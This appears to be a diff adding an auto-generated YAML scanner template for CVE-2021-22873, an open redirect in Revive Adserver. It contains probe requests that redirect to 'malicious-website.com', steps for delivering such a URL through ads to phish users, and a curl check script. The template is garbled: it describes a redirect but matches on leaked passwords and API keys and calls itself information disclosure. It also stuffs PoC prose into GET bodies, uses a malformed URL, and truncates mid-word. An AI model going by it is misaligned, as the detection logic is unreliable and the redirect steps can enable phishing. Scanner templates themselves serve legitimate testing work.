@@ -1,0 +1,150 @@
+Id:
+VulnIde: 'vuln-Tss-5701'
+Name: 'CVE-2021-22873-revive-adserver revive_adserver 指向未可信站点的url重定向（开放重定向）'
+CVEId: 'CVE-2021-22873'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/lg.php?dest=https://malicious-website.com'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      # Steps to Reproduce
+      Deploy Revive Adserver version before 5.1.0.
+      Craft a malicious URL with the dest, oadest, or ct0 parameters pointing to a malicious website.
+      Deliver the malicious URL as part of an ad.
+      When a user clicks on the ad, they will be redirected to the malicious website.
+      # Disclaimer
+      This proof of concept is for educational purposes only. Use it responsibly and only on systems you have permission to test. The author is not responsible for any misuse or damage caused.
+      #UTE-2021-22873 -恢复广告服务器开放重定向漏洞
+      Revive Adserver 5.1.0版本之前的版本容易受到通过lg.php和ck.php交付脚本的dest、oadest和/或ct 0参数打开重定向的影响。最初，该功能旨在允许第三方广告服务器在投放广告时跟踪指标。然而，出于安全考虑，通过重定向进行第三方点击跟踪不再被认为是可行的选择，导致该功能被删除并重新分类为安全漏洞。
+      #影响
+      Revive Adserver中的开放重定向漏洞可能允许攻击者制作恶意URL，将用户重定向到任意网站。这可能会被滥用进行网络钓鱼攻击、传播恶意软件或诱骗用户访问恶意网站。
+      # PoC 攻击
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/lg.php？dest=https://malicious-website.com'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      主 持 人  ：example.com
+      #复制步骤
+      部署Revive Adserver 5.1.0之前版本。
+      使用指向恶意网站的dest、oadest或ct 0参数制作恶意URL。
+      将恶意URL作为广告的一部分传递。
+      当用户点击广告时，他们将被重定向到恶意网站。
+      #免责声明
+      此概念证明仅用于教育目的。负责任地使用它，并且仅在您有权测试的系统上使用它。作者对造成的任何不当使用或损坏不承担责任。
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-22873-revive-adserver revive_adserver 指向未可信站点的url重定向（开放重定向）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2021-22873 -恢复广告服务器开放重定向漏洞%3C/p%3E
+  %3Cp%3ERevive Adserver 5.1.0版本之前的版本容易受到通过lg.php和ck.php交付脚本的dest、oadest和/或ct 0参数打开重定向的影响。最初，该功能旨在允许第三方广告服务器在投放广告时跟踪指标。然而，出于安全考虑，通过重定向进行第三方点击跟踪不再被认为是可行的选择，导致该功能被删除并重新分类为安全漏洞。%3C/p%3E
+  %3Cp%3E#影响%3C/p%3E
+  %3Cp%3ERevive Adserver中的开放重定向漏洞可能允许攻击者制作恶意URL，将用户重定向到任意网站。这可能会被滥用进行网络钓鱼攻击、传播恶意软件或诱骗用户访问恶意网站。%3C/p%3E
+  %3Ch1%3EPoC 攻击%3C/h1%3E
+  %3Cp%3EGET /lg.php？dest=https://malicious-website.com HTTP/1.1%3Cbr%3E
+  主 持 人 ：example.com%3C/p%3E
+  %3Cp%3E#复制步骤%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E部署Revive Adserver 5.1.0之前版本。
+  使用指向恶意网站的dest、oadest或ct 0参数制作恶意URL。
+  将恶意URL作为广告的一部分传递。
+  当用户点击广告时，他们将被重定向到恶意网站。
+  %3C/pre%3E
+  %3Cp%3E#免责声明%3C/p%3E
+  %3Cp%3E此概念证明仅用于教育目的。负责任地使用它，并且仅在您有权测试的系统上使用它。作者对造成的任何不当使用或损坏不承担责任。%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  #!/bin/bash
+  target="$1"
+  path="/revive/www/delivery/lg.php?dest=http://www.example.com"
+  response_headers=$(curl -k -sI "$target$path")
+  location=$(echo "$response_headers" | grep -i "^Location:" | awk '{print $2}' | tr -d '\r')
+  echo "Vulnerable - $target$path"
+  echo "Redirect-Location - $location"
+  # CVE-2021-22873 - Revive Adserver Open Redirect Vulnerability
+  Revive Adserver before version 5.1.0 is vulnerable to open redirec
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-9970）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109970
+  https://github.com/K3ysTr0K3R/CVE-2021-22873-EXPLOIT
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-22873-revive-adserver revive_adserver 指向未可信站点的url重定向（开放重定向）
+    Description: |
+      【语料描述】CVE-2021-22873-revive-adserver revive_adserver 指向未可信站点的url重定向（开放重定向）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2021-22873 -恢复广告服务器开放重定向漏洞%3C/p%3E
+      %3Cp%3ERevive Adserver 5.1.0版本之前的版本容易受到通过lg.php和ck.php交付脚本的dest、oadest和/或ct 0参数打开重定向的影响。最初，该功能旨在允许第三方广告服务器在投放广告时跟踪指标。然而，出于安全考虑，通过重定向进行第三方点击跟踪不再被认为是可行的选择，导致该功能被删除并重新分类为安全漏洞。%3C/p%3E
+      %3Cp%3E#影响%3C/p%3E
+      %3Cp%3ERevive Adserver中的开放重定向漏洞可能允许攻击者制作恶意URL，将用户重定向到任意网站。这可能会被滥用进行网络钓鱼攻击、传播恶意软件或诱骗用户访问恶意网站。%3C/p%3E
+      %3Ch1%3EPoC 攻击%3C/h1%3E
+      %3Cp%3EGET /lg.php？dest=https://malicious-website.com HTTP/1.1%3Cbr%3E
+      主 持 人 ：example.com%3C/p%3E
+      %3Cp%3E#复制步骤%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E部署Revive Adserver 5.1.0之前版本。
+      使用指向恶意网站的dest、oadest或ct 0参数制作恶意URL。
+      将恶意URL作为广告的一部分传递。
+      当用户点击广告时，他们将被重定向到恶意网站。
+      %3C/pre%3E
+      %3Cp%3E#免责声明%3C/p%3E
+      %3Cp%3E此概念证明仅用于教育目的。负责任地使用它，并且仅在您有权测试的系统上使用它。作者对造成的任何不当使用或损坏不承担责任。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      #!/bin/bash
+      target="$1"
+      path="/revive/www/delivery/lg.php?dest=http://www.example.com"
+      response_headers=$(curl -k -sI "$target$path")
+      location=$(echo "$response_headers" | grep -i "^Location:" | awk '{print $2}' | tr -d '\r')
+      echo "Vulnerable - $target$path"
+      echo "Redirect-Location - $location"
+      # CVE-2021-22873 - Revive Adserver Open Redirect Vulnerability
+      Revive Adserver before version 5.1.0 is vulnerable to open redirec
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-9970）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-9970)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-9970). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
